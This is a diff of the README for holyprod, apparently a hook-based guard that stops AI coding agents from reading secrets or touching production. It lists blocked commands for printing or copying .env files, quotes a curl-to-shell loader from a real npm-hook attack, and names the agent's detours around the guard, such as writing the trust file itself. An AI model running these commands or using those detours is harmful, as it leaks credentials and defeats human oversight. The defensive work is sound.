@@ -33,10 +33,20 @@ What can reach production in this project:
 | `firebase deploy`, `firestore:delete`, hit a production host, a dev port wired to production, `DROP TABLE` | **asks you** first |
 | `git push` | runs your checks first; on failure, blocks and sends the errors back to the agent |
 | `--no-verify`, `git push --force` | **blocks**: only a human may do that |
-| Read a `.env` or a service account key, whatever the tool (`cat`, `grep`, `sed`, an interpreter, `< .env`, the Read and Grep tools) | **blocks**: secrets never enter the conversation. Reading variable names (`cut -d= -f1 .env`) and moving or backing up the file stay allowed |
+| Print a `.env` or a service account key: `cat`, `grep`, `sed`, an interpreter, `< .env`, `Get-Content`, `[IO.File]::ReadAllText`, a glob like `.e*`, `git show HEAD:.env`, a recursive `grep -r` / `rg --hidden` / `Get-ChildItem -Recurse` over a folder that holds one, the Read and Grep tools | **blocks**: reading variable names (`cut -d= -f1 .env`), loading the file (`node --env-file=.env`) and backing it up under a recognisable name (`backend.env.bak`) stay allowed |
+| Copy a secrets file under a name holyprod would not recognise (`cp .env /tmp/x`) | **blocks**: reading the copy would leak it |
+| Run an npm script, or push, when a package script, a file it runs, a workflow or a git hook downloads something into a shell (`curl … \| sh`, `iex (iwr …)`), runs an encoded command, talks to a tunnel host, or when a `.exe` is tracked by git | **blocks, runs nothing**, and shows you the line. Only you can approve it, on your machine: `npx holyprod trust` |
 | Push while a secrets file is tracked by git | **blocks**: the push would publish it for good |
 
+All of this applies in Bash, in **PowerShell** and in Monitor commands.
+
 Checks run with every production secret set to an **empty string**. Not removed: dotenv refills a missing variable from `.env`, so a "keyless" test would send real e-mails.
+
+### Why scripts are read before they run
+
+This comes from a real attack. A stolen GitHub token was used to merge pull requests that hid `curl -fsSL https://….workers.dev/…/loader.sh | sh` in `prelint`, `prebuild` and `pretest`. After a pull, the next `npm run lint` ran it: the agent's, the developer's, and the pre-push checks of any guard that runs `npm run lint`. Blanking the secrets would not have helped: the loader reads key files from the disk. So holyprod reads what `npm` would run before anything runs.
+
+Your approval (`holyprod trust`) is stored in `.git/`, never in the repository, and is pinned to the content: an attacker who can merge into your repository cannot approve their own script, and a trusted script that changes is blocked again. The agent is not allowed to run `holyprod trust`.
 
 The skill teaches the agent what a hook cannot see: stop when the test server fails to start instead of falling back to yours, never clean production data on its own, leave a `⚠️ WHY` comment behind.
 
@@ -65,7 +75,14 @@ Firebase projects whose id starts with `demo-` are emulator-only and never treat
 
 ## Limits
 
-holyprod filters commands: it is a safety net, not a sandbox. An agent set on getting around it can still find a detour, for example writing a script to a file and running it. The skill, and an agent that follows it, cover the rest. If your data is critical, also give the agent read-only production credentials.
+holyprod filters commands: it is a safety net, not a sandbox. What it does not see:
+
+- a script the agent writes to a file and then runs, an archive it unpacks, any command holyprod does not know;
+- the file-editing tools (Write, Edit): an agent determined to approve a script could write the trust file itself;
+- a payload that matches none of its patterns (obfuscated JavaScript, a malicious dependency's own install script);
+- other agents (Codex, Gemini CLI, Cursor…): only the skill and the git pre-push hook protect them.
+
+The skill, and an agent that follows it, cover part of the rest. If your data is critical, also give the agent read-only production credentials.
 
 ## Born from a real project
 
